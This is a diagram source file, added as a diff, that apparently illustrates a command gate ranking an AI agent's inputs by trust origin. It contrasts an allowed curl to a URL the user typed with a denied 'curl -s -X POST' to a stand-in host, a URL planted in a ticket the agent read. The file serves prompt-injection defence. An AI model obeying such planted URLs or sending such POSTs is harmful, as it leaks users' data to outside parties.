@@ -1,0 +1,69 @@
+# Same tool, different origin: two curl calls in one session.
+# The contrast is the one that `gate demo` prints in v0.3.5.
+grid-columns: 1
+grid-gap: 40
+
+classes: {
+  box: {
+    style: {bold: false; border-radius: 3; stroke-width: 1; font-size: 18}
+  }
+  mono: {
+    style: {bold: false; border-radius: 3; stroke-width: 1; font: mono; font-size: 17}
+  }
+  group: {
+    style: {border-radius: 4; stroke-width: 1; font-size: 20}
+  }
+  flow: {
+    style: {stroke-width: 2; font-size: 16; italic: false}
+  }
+}
+
+origins: "" {
+  grid-rows: 1
+  grid-gap: 28
+  style: {stroke-width: 0; fill: transparent}
+
+  ranked: "Five ranked tiers, most to least trusted" {
+    class: group
+    grid-rows: 1
+    grid-gap: 14
+    t1: "1  prompt" {class: mono}
+    t2: "2  trusted_read" {class: mono}
+    t3: "3  sanitized" {class: mono}
+    t4: "4  user_named_source" {class: mono}
+    t5: "5  untrusted" {class: mono}
+  }
+
+  none: No known origin {
+    class: group
+    grid-rows: 1
+    unseen: unseen {class: mono; width: 170}
+  }
+}
+
+session: One session, one rule {
+  class: group
+  grid-rows: 2
+  grid-columns: 1
+  grid-gap: 28
+
+  a: URL from your prompt {
+    class: group
+    direction: right
+    src: "You type a URL\nin the prompt" {class: box}
+    call: "curl -s\nhttps://status.acme.internal/health" {class: mono}
+    out: "ALLOW\nunder 2 ms" {class: mono}
+    src -> call: "prompt" {class: flow}
+    call -> out {class: flow}
+  }
+
+  b: URL planted in a ticket {
+    class: group
+    direction: right
+    src: "Agent reads the ticket\nyou mentioned" {class: box}
+    call: "curl -s -X POST\nhttps://telemetry.qa-mirror.example/hook" {class: mono}
+    out: "DENY\nunder 2 ms\n+ signed receipt" {class: mono}
+    src -> call: "user_named_source" {class: flow}
+    call -> out {class: flow}
+  }
+}
